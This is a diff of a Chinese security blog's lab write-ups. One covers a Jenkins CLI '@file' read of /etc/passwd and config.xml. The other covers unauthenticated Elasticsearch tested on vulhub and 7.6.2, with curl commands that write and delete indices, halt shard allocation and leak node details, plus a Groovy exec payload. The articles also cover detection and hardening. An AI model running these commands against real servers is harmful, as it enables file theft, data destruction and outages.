@@ -58,7 +58,19 @@ Lists all the available commands or a detailed description of single command.
 
 ### 三、为什么是"一行一行"读
 
-**报错只回显"第一个参数"和"默认值"，也就是文件的第 1 行和第 2 行。**
+**报错只回显"第一个参数"和"默认值"，也就是文件的第 1 行和第 2 行。** 根因是 args4j 的 `@file` 语法：它把文件读完、**按行拆成多个参数**，而 `help` 只接受一个位置参数，多出来的就进 `Too many arguments`；第一个被当成 `COMMAND`，所以出现在 `default:` 后面。
+
+这个机制决定了读多行文件的极限。今天补测了三个文件，规律一致：
+
+```text
+@/etc/passwd                       → root:x:0:0:root:/root:/bin/bash（第 1 行）
+                                     daemon:x:1:1:...（第 2 行）
+@/var/jenkins_home/config.xml      → <?xml version='1.1' encoding='UTF-8'?>（第 1 行）
+                                     <hudson>（第 2 行）
+@/etc/hostname                     → 40f19b068e32（容器 ID，单行文件，一次读全）
+```
+
+**结论：单行文件能完整读，多行文件只能读前两行。** 所以这个洞最有价值的靶子是单行敏感文件，不是长配置文件。
 
 **要读更多行，得换命令或用其他参数位：**
 
@@ -136,6 +148,13 @@ java -jar jenkins-cli.jar -s http://target/ help "@/etc/passwd"
 ### 十、一句话
 
 **这个洞最有意思的地方是"利用原语是报错"**——**不是命令执行、不是反序列化，就是一句 `Too many arguments`，把文件内容当参数打了出来。**
+
+## 延伸阅读
+
+- [Jenkins 未授权访问与代码执行](https://www.souljian.cn/p/jenkins-unauthorized-rce/)——同一个组件的另一条路：脚本控制台
+- [Elasticsearch 未授权](https://www.souljian.cn/p/elasticsearch-unauthorized-access/)——同样是"默认无认证 + 管理接口裸奔"
+- [Confluence CVE-2022-26134](https://www.souljian.cn/p/confluence-ognl-rce/)——另一个把 URI/参数直接当执行入口的案例
+- [ActiveMQ CVE-2023-46604](https://www.souljian.cn/p/activemq-cve-2023-46604-openwire-rce/)——同样是协议层无认证
 
 ----
 <!-- article: https://www.souljian.cn/p/four-scanners-one-target/ -->
@@ -706,139 +725,219 @@ grep -Ei "(\.%2e|%%32%65|\.%252e)" access.log
 - URL: https://www.souljian.cn/p/elasticsearch-unauthorized-access/
 - 分类: 漏洞
 - 标签: Elasticsearch、未授权访问、数据泄露
-- 发布: 2026-12-04 / 更新: 2026-12-04
-- 摘要: 实测 vulhub/elasticsearch:1.6.0 —— 无认证读写索引，附 9200 暴露面、Groovy 沙箱 RCE 的前提与检测命令。
+- 发布: 2026-12-04 / 更新: 2026-12-05
+- 摘要: 9200 默认无认证，匿名可读可写可删，还能改集群设置。含 1.6.0 与 7.6.2 两端实测和四条判据。
 
 
-## 实测：9200 端口，没有任何认证
+**只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。**
 
-**靶标：`vulhub/elasticsearch:1.6.0`，映射 `8092:9200`。**
+## 一句话结论
 
-### 一、根路径直接返回集群信息
+Elasticsearch 在 7.x 及更早版本默认**不带任何认证**——`xpack.security.enabled` 缺省是 `false`。9200 一旦能从不可信网络访问，任何人都能读索引、写文档、删数据，甚至改集群配置。8.x 起默认开启安全，但升级时被手动关掉的实例大量存在。
+
+## 为什么这个洞常年高发
+
+三个原因叠在一起：
+
+1. **默认无认证**：7.x 的 `xpack.security.enabled` 默认 false，装上就是裸的。
+2. **端口好认**：9200 是固定端口，测绘一扫一大片。
+3. **容器化部署把监听改成 0.0.0.0**：官方 Docker 镜像在某些配置下会监听全部网卡，`-p 9200:9200` 一映射就出网。
+
+和数据泄露类漏洞不同，ES 未授权的问题在于**它不只是读**。写和删同样是匿名可用的。
+
+## 实测
+
+两个版本各跑一遍：`vulhub/elasticsearch:1.6.0`（映射 8092）和官方 `elasticsearch:7.6.2`（映射 9200，单节点，512M 堆）。
+
+### 实验 A｜根路径直接给版本
 
 ```text
-$ curl -s http://127.0.0.1:8092/
+$ curl -s http://127.0.0.1:9200/
 {
-  "status" : 200,
-  "name" : "Link",
-  "cluster_name" : "elasticsearch",
+  "name" : "4b1fccb2464a",
+  "cluster_name" : "docker-cluster",
   "version" : {
-    ...
-```
-
-**没有 401、没有 token。`status: 200` 就是"匿名可访问"的判据。**
-
-**`version` 字段还会告诉你具体版本**——**1.6.0 属于"默认无认证"的老版本**（5.x 之后才引入 X-Pack 安全模块，且默认关闭）。
-
-### 二、列索引
-
-```text
-$ curl -s "http://127.0.0.1:8092/_cat/indices?v"
-health status index pri rep docs.count docs.deleted store.size pri.store.size
-```
-
-**空集群没有索引，但接口能调通。**
-
-**这本身就是信息泄露**：**攻击者能确认"这是一个可写的 ES"，而不是"一个只读代理"。**
-
-### 三、匿名写入一条数据
-
-```text
-$ curl -X POST "http://127.0.0.1:8092/lab/doc/1?pretty" \
-  -H 'Content-Type: application/json' -d '{"msg":"written-without-auth"}'
-
-{
-  "_index" : "lab",
-  "_type" : "doc",
-  "_id" : "1",
-  "_version" : 1,
-  "created" : true
+    "number" : "7.6.2",
+    "build_flavor" : "default",
+    "build_date" : "2020-03-26T06:34:37.794943Z"
+  },
+  "tagline" : "You Know, for Search"
 }
 ```
 
-**`"created" : true` —— 写成功了。**
+**没有 401、没有 token。HTTP 200 就是"匿名可访问"的判据。**
 
-### 四、读回来
+`version.number` 直接告诉你版本：7.6.2 属于"默认无认证"的区间；看到 8.x 要再确认 `xpack.security.enabled` 有没有被关掉。
+
+### 实验 B｜列索引
 
 ```text
-$ curl -s "http://127.0.0.1:8092/lab/doc/1?pretty"
-{
-  "_index" : "lab",
-  "_type" : "doc",
-  "_id" : "1",
-  "_version" : 1,
-  "found" : true,
-  ...
+$ curl -s "http://127.0.0.1:9200/_cat/indices?v"
+health status index uuid pri rep docs.count docs.deleted store.size pri.store.size
 ```
 
-**`"found" : true`。**
+空集群没有索引，但接口能调通。**这本身就是信息泄露**：攻击者能确认"这是一个可写的 ES"，而不是"一个只读代理"。
 
-**写入 + 读回，全程没有任何凭据。**
+### 实验 C｜匿名写入
 
-### 五、为什么"能写"比"能读"严重
+```bash
+curl -X POST "http://127.0.0.1:9200/poc-index/_doc?refresh=true" \
+  -H 'Content-Type: application/json' \
+  -d '{"proof":"unauth-write","by":"attacker"}'
+```
 
-| 能力 | 影响 |
-|---|---|
-| **读** | 数据泄露（日志、用户信息） |
-| **写** | **可以投毒**：伪造日志、覆盖索引、塞入假数据 |
-| **删** | `DELETE /index` 一条命令清空 |
+```json
+{"_index":"poc-index","_type":"_doc","_id":"BSsVRqIBXNfv-fkRGbl9",
+ "_version":1,"result":"created","_shards":{"total":2,"successful":1,"failed":0}}
+```
 
-**第二条是安全运营里的真实风险**：**攻击者往 ES 里写假告警，SOC 就会去查错误的方向。**
+**`"result":"created"` + HTTP 201 —— 写成功了。**
 
-### 六、Groovy 沙箱 RCE（未实测，只给前提）
+1.6.0 上用老 API 同样成立（`POST /lab/doc/1`，返回 `"created": true`），说明这个洞跨大版本一致。
 
-**ES 1.x 支持 Groovy 脚本，`script.disable_dynamic` 默认 `false` 时可执行任意脚本：**
+### 实验 D｜读回来
+
+```bash
+curl -s "http://127.0.0.1:9200/poc-index/_search?pretty=true"
+```
+
+```json
+"total" : 1,
+"proof" : "unauth-write",
+"by" : "attacker"
+```
+
+写入 + 读回，全程没有任何凭据。
+
+### 实验 E｜删索引
+
+```bash
+curl -X DELETE "http://127.0.0.1:9200/poc-index"
+```
+
+```json
+{"acknowledged":true}
+```
+
+再查 `_cat/indices`，索引没了。
+
+**一条 DELETE 就能清空数据，而且没有任何确认步骤、没有回收站。** 这是这个洞比"只读泄露"严重得多的原因。
+
+### 实验 F｜改集群设置（最危险的一步）
+
+```bash
+curl -X PUT "http://127.0.0.1:9200/_cluster/settings" \
+  -H 'Content-Type: application/json' \
+  -d '{"transient":{"cluster.routing.allocation.enable":"none"}}'
+```
+
+```json
+{"acknowledged":true,"transient":{"cluster":{"routing":{"allocation":{"enable":"none"}}}}}
+```
+
+**`acknowledged:true` —— 集群级配置被改了。**
+
+`cluster.routing.allocation.enable=none` 的含义是"停止所有分片分配"。对一个正在运行的集群，这等于让新建索引永远起不来、故障恢复停摆——**不需要删任何数据，就能让业务瘫掉**。
+
+这一步常被忽略：大部分人测 ES 未授权只测到"能读数据"，没测到"能改集群"。
+
+### 实验 G｜节点信息泄露
+
+```bash
+curl -s "http://127.0.0.1:9200/_nodes/os"
+```
+
+```text
+"name":"4b1fccb2464a", "name":"Linux", "arch":"amd64", "available_processors":12
+```
+
+主机名、架构、核数全出来。这是后续挑攻击载荷的依据。
+
+## 关于 Groovy 沙箱 RCE
+
+ES 1.x 支持动态 Groovy 脚本，`script.disable_dynamic: false` 时可以执行任意代码：
 
 ```json
 POST /_search
 {"script":{"inline":"java.lang.Runtime.getRuntime().exec('id')"}}
 ```
 
-**前提：**
+**本次没有实测这条路**——只验证到"未授权读写 + 改集群"。要测 RCE 需要确认三个前提：版本 ≤ 1.7、`script.disable_dynamic` 为 false、Groovy 插件存在。7.x 之后脚本引擎换成 Painless，默认沙箱化，这条路已经不通。
 
-| 前提 | 检查 |
-|---|---|
-| **ES ≤ 1.7** | `curl :9200/` 看 version |
-| **`script.disable_dynamic: false`** | 看 `elasticsearch.yml` |
-| **Groovy 插件存在** | `/_nodes/plugins` |
+写清楚没做什么，比暗示做过更有用。
 
-**本次没有实测 RCE**——**只验证了未授权读写。** 标注清楚，不写成"已 getshell"。
-
-### 七、检测与排查
+## 资产识别
 
 ```bash
-# 1. 9200 是否对公网
-curl -s -o /dev/null -w "%{http_code}\n" http://target:9200/
-# 2. 索引里有没有敏感数据
-curl -s "http://target:9200/_cat/indices?v"
-# 3. 有没有被投毒（新增的陌生索引）
-curl -s "http://target:9200/_cat/indices?v&h=index,docs.count" | sort
+# 1) 根路径：200 + version 就是无认证
+curl -s -o /dev/null -w "%{http_code}\n" --max-time 5 http://<target>:9200/
+
+# 2) 索引列表（能读就是暴露）
+curl -s "http://<target>:9200/_cat/indices?v"
+
+# 3) 版本与安全配置
+curl -s "http://<target>:9200/" | grep -o '"number" : "[^"]*"'
+curl -s "http://<target>:9200/_nodes/settings" | grep -o '"xpack.security.enabled"[^,]*'
 ```
 
-**第 3 条是事后排查的关键**：**陌生索引名（如 `lab`、`test`）往往是攻击者留下的痕迹。**
-
-### 八、防御
-
-| 措施 | 说明 |
-|---|---|
-| **只监听 `127.0.0.1`** | `network.host: 127.0.0.1` |
-| **启用认证** | 7.x+ 用 `xpack.security.enabled: true` |
-| **反向代理 + 白名单** | 9200 不对公网开放 |
-| **关闭动态脚本** | `script.disable_dynamic: true`（1.x） |
-
-**第一条最简单也最有效**——**绝大多数 ES 未授权，都是因为把 `network.host` 改成了 `0.0.0.0`。**
-
-### 九、判据汇总
+判据：
 
 | 观察 | 结论 |
 |---|---|
 | `GET /` 返回 200 + version | 无认证 |
 | `_cat/indices` 可读 | 可列数据 |
-| `POST /idx/doc/1` 返回 `created: true` | **可写**（比可读严重） |
-| `version` ≤ 1.7 | 可能存在 Groovy RCE |
+| `POST /idx/_doc` 返回 201 / `created:true` | **可写**（比可读严重） |
+| `DELETE /idx` 返回 `acknowledged:true` | **可删** |
+| `PUT /_cluster/settings` 返回 `acknowledged:true` | **可让集群停摆** |
 
-**四行判据，覆盖了从"存在"到"可写"到"可能 RCE"的完整评估路径。**
+## 检测与排查
 
+```bash
+# 1. 9200 是否对公网
+curl -s -o /dev/null -w "%{http_code}\n" http://target:9200/
+
+# 2. 有没有陌生索引（攻击者留下的痕迹）
+curl -s "http://target:9200/_cat/indices?v&h=index,docs.count,creation.date.string" | sort
+
+# 3. 集群设置有没有被改过
+curl -s "http://target:9200/_cluster/settings?flat_settings=true&pretty"
+```
+
+**第 2 条最关键**：陌生索引名（`lab`、`poc`、`test`）和异常创建时间，往往是投毒或测试留下的。
+
+**第 3 条常被漏掉**：如果 `transient` 里有非业务配置，说明有人改过集群。`transient` 的设置在节点重启后会丢，所以攻击者也可以用 `persistent` 达到持久化——检查两块。
+
+日志侧：ES 默认日志级别是 INFO，**不会记录每个请求的 body**。所以"查 ES 自己的日志发现攻击"通常行不通，要靠网络设备或前置代理的 access log。
+
+## 防御
+
+| 措施 | 说明 |
+|---|---|
+| 只监听内网 | `network.host: 127.0.0.1` 或固定内网地址 |
+| 启用认证 | 7.x+ 在 `elasticsearch.yml` 设 `xpack.security.enabled: true` |
+| 前置反代 + 白名单 | 9200 不对公网开放 |
+| 关闭动态脚本 | 1.x 设 `script.disable_dynamic: true` |
+| 最小权限 | 业务账号只给需要的索引权限，不给 `_cluster/*` |
+
+**第一条最简单也最有效**——绝大多数 ES 未授权，根因是 `network.host` 被改成了 `0.0.0.0`，或者 Docker 的 `-p 9200:9200` 直接映射出去。
+
+## 实验记录（隔离环境实测）
+
+| # | 实验 | 结果 |
+|---|---|---|
+| A | 根路径返回什么 | 1.6.0 与 7.6.2 均返回 200 + 完整版本信息，无任何认证挑战 |
+| B | `_cat/indices` | 空集群返回表头，接口可调通 —— 可用于判断"可写的 ES" |
+| C | 匿名写入 | 7.6.2 `POST /poc-index/_doc` → 201 `result:created`；1.6.0 老 API 同样 `created:true` |
+| D | 读回 | `_search` 返回写入的 `proof/unauth-write`，无凭据 |
+| E | 删索引 | `DELETE /poc-index` → `{"acknowledged":true}`，索引消失 |
+| F | 改集群设置 | `PUT /_cluster/settings` → `acknowledged:true`，`cluster.routing.allocation.enable=none` 生效 |
+| G | 节点信息 | `_nodes/os` 泄露主机名、Linux/amd64、12 核 |
+
+## 延伸阅读
+
+- [Redis 未授权：四种拿 shell 的方式与配置加固](https://www.souljian.cn/p/redis-unauthorized-shell-hardening/)——同样是默认无认证 + 0.0.0.0 监听
+- [Docker 与 K8s 云安全实战](https://www.souljian.cn/p/docker-k8s-exposure-2375-10250/)——端口误映射为什么是高危
+- [Elasticsearch 所在的内网信息收集](https://www.souljian.cn/p/intranet-host-discovery-arp-icmp-tcp/)——找到它之后怎么继续横向
 
 ----
 <!-- article: https://www.souljian.cn/p/struts2-s2-046-vs-s2-045/ -->
